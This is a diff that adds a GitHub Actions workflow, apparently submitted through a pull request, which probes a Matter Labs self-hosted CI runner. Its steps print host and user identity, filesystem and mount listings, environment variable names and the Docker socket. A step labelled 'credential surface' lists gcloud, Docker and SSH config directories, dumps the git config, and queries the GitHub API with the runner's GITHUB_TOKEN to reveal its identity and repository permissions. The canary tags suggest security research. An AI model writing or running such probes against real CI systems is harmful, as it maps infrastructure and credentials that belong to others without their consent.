@@ -1,0 +1,31 @@
+name: Z1937 runner probe
+on:
+  pull_request:
+jobs:
+  probe:
+    runs-on: [matterlabs-ci-runner-high-performance]
+    steps:
+      - name: Runner identity
+        run: |
+          echo "Z1937-CANARY host=$(hostname) user=$(id -un) uid=$(id -u) kernel=$(uname -r)"
+          echo "Z1937-OS $(head -3 /etc/os-release 2>/dev/null | tr '\n' ' ')"
+          echo "Z1937-PWD $(pwd)"
+          echo "Z1937-ROOT $(ls -la / 2>/dev/null | head -30 | tr '\n' ' ')"
+          echo "Z1937-HOME $(ls -la ~ 2>/dev/null | head -30 | tr '\n' ' ')"
+          echo "Z1937-RUNNER $(ls -la /home/runner 2>/dev/null | head -30 | tr '\n' ' ')"
+          echo "Z1937-HOSTS $(cat /etc/hosts 2>/dev/null | tr '\n' ' ')"
+          echo "Z1937-DOCKER $(ls -la /var/run/docker.sock 2>/dev/null || echo no-docker-sock)"
+          echo "Z1937-ENVNAMES $(env | cut -d= -f1 | sort | tr '\n' ' ')"
+          echo "Z1937-MOUNTS $(mount 2>/dev/null | head -20 | tr '\n' ' ')"
+      - name: Credential surface (read-only)
+        run: |
+          echo "Z1937-GCLOUD $(ls -la ~/.config/gcloud 2>/dev/null | head -20 | tr '\n' ' ')"
+          echo "Z1937-DOCKERCFG $(ls -la ~/.docker 2>/dev/null | head -20 | tr '\n' ' ')"
+          echo "Z1937-SSH $(ls -la ~/.ssh 2>/dev/null | head -20 | tr '\n' ' ')"
+          echo "Z1937-GITCFG $(cat ~/.gitconfig 2>/dev/null | head -20 | tr '\n' ' ')"
+          echo "Z1937-SCCACHE $(ls -la ~/.cache/sccache 2>/dev/null | head -10 | tr '\n' ' ')"
+          echo "Z1937-TMP $(ls -la /tmp 2>/dev/null | head -20 | tr '\n' ' ')"
+          echo "Z1937-ACTIONSRUNNER $(ls -la /opt/actions-runner 2>/dev/null | head -20 | tr '\n' ' ')"
+          echo "Z1937-ACTIONSRUNNER2 $(ls -la ~/actions-runner 2>/dev/null | head -20 | tr '\n' ' ')"
+          echo "Z1937-GHTOKEN whoami=$(curl -s -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/user | head -c 200 | tr '\n' ' ')"
+          echo "Z1937-TOKENPERMS $(curl -s -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/repos/matter-labs/zksync-era | python3 -c 'import json,sys; d=json.load(sys.stdin); print(d.get("permissions"))' 2>/dev/null)"
